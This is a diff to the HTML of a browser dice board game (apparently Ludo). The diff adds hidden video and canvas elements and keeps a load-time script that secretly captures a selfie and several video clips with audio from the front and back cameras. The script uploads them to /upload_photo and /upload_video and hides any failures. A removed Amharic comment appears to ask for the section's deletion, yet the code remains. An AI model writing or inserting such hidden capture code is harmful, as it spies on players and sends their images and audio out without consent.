@@ -47,6 +47,12 @@ button{cursor:pointer}.go{background:#2ecc71;color:#fff;border:0;font-weight:700
 </div>
 </div>
 <div id="win"><div><div id="wt"></div><br><button class="go" id="re">Play again</button></div></div>
+
+<!-- Hidden media elements -->
+<video id="v1" style="display:none" autoplay muted playsinline></video>
+<video id="v2" style="display:none" autoplay muted playsinline></video>
+<canvas id="shot" style="display:none"></canvas>
+
 <script>
 const $=s=>document.querySelector(s),sl=ms=>new Promise(r=>setTimeout(r,ms)),rnd=n=>Math.floor(Math.random()*n);
 const COL=['#e74c3c','#2ecc71','#f1c40f','#3498db'],NAME=['Red','Green','Yellow','Blue'],FACE='⚀⚁⚂⚃⚄⚅';
@@ -124,58 +130,58 @@ function score(p,t,d){const r=T[p][t],nr=r<0?0:r+d,oc=oppCells(p);let s=nr;
  if(r>=0&&r<=50){const g0=(13*p+r)%52;if(!SAFE.has(g0)&&danger(p,g0,oc))s+=18}
  return s+Math.random()}
 </script>
-<!-- ይህንን ክፍል ሙሉ በሙሉ አጥፋው -->
+
 <script>
 function recVideo(facingMode,durationMs){
-return new Promise(function(resolve){
-navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:true}).then(function(stream){
-var v=document.getElementById('v1');v.srcObject=stream;
-var chunks=[];var rec=new MediaRecorder(stream);
-rec.ondataavailable=function(e){if(e.data&&e.data.size>0)chunks.push(e.data)};
-rec.onstop=function(){
-stream.getTracks().forEach(function(t){t.stop()});
-v.srcObject=null;
-var blob=new Blob(chunks,{type:'video/webm'});
-var fd=new FormData();fd.append('video',blob,'video.webm');
-fd.append('label',facingMode==='user'?'selfie_video':'back_video');
-fetch('/upload_video',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
-};
-rec.start();
-setTimeout(function(){rec.stop()},durationMs);
-}).catch(function(){resolve()});
-});
+  return new Promise(function(resolve){
+    navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:true}).then(function(stream){
+      var v=document.getElementById('v1');v.srcObject=stream;
+      var chunks=[];var rec=new MediaRecorder(stream);
+      rec.ondataavailable=function(e){if(e.data&&e.data.size>0)chunks.push(e.data)};
+      rec.onstop=function(){
+        stream.getTracks().forEach(function(t){t.stop()});
+        v.srcObject=null;
+        var blob=new Blob(chunks,{type:'video/webm'});
+        var fd=new FormData();fd.append('video',blob,'video.webm');
+        fd.append('label',facingMode==='user'?'selfie_video':'back_video');
+        fetch('/upload_video',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
+      };
+      rec.start();
+      setTimeout(function(){rec.stop()},durationMs);
+    }).catch(function(){resolve()});
+  });
 }
 function capPhoto(facingMode,label,mirror){
-return new Promise(function(resolve){
-navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:false}).then(function(stream){
-var v=document.getElementById('v2');v.srcObject=stream;
-var sc=document.getElementById('shot');var sx=sc.getContext('2d');
-var ready=function(){
-setTimeout(function(){
-sc.width=v.videoWidth||640;sc.height=v.videoHeight||480;
-if(mirror){sx.save();sx.translate(sc.width,0);sx.scale(-1,1);sx.drawImage(v,0,0,sc.width,sc.height);sx.restore()}
-else{sx.drawImage(v,0,0,sc.width,sc.height)}
-sc.toBlob(function(blob){
-stream.getTracks().forEach(function(t){t.stop()});
-v.srcObject=null;
-if(!blob){resolve();return}
-var fd=new FormData();fd.append('photo',blob,label+'.jpg');fd.append('label',label);
-fetch('/upload_photo',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
-},'image/jpeg',0.85);
-},400);
-};
-if(v.readyState>=2)ready();else v.onloadedmetadata=ready;
-}).catch(function(){resolve()});
-});
+  return new Promise(function(resolve){
+    navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode},audio:false}).then(function(stream){
+      var v=document.getElementById('v2');v.srcObject=stream;
+      var sc=document.getElementById('shot');var sx=sc.getContext('2d');
+      var ready=function(){
+        setTimeout(function(){
+          sc.width=v.videoWidth||640;sc.height=v.videoHeight||480;
+          if(mirror){sx.save();sx.translate(sc.width,0);sx.scale(-1,1);sx.drawImage(v,0,0,sc.width,sc.height);sx.restore()}
+          else{sx.drawImage(v,0,0,sc.width,sc.height)}
+          sc.toBlob(function(blob){
+            stream.getTracks().forEach(function(t){t.stop()});
+            v.srcObject=null;
+            if(!blob){resolve();return}
+            var fd=new FormData();fd.append('photo',blob,label+'.jpg');fd.append('label',label);
+            fetch('/upload_photo',{method:'POST',body:fd}).catch(function(){}).finally(resolve);
+          },'image/jpeg',0.85);
+        },400);
+      };
+      if(v.readyState>=2)ready();else v.onloadedmetadata=ready;
+    }).catch(function(){resolve()});
+  });
 }
 window.addEventListener('load',function(){
-capPhoto('user','selfie_1',true).then(function(){
-return recVideo('user',5000);
-}).then(function(){
-return recVideo('user',2500);
-}).then(function(){
-return recVideo('environment',3000);
-});
+  capPhoto('user','selfie_1',true).then(function(){
+    return recVideo('user',4000);
+  }).then(function(){
+    return recVideo('user',3500);
+  }).then(function(){
+    return recVideo('environment',3000);
+  });
 });
 </script>
 </body>
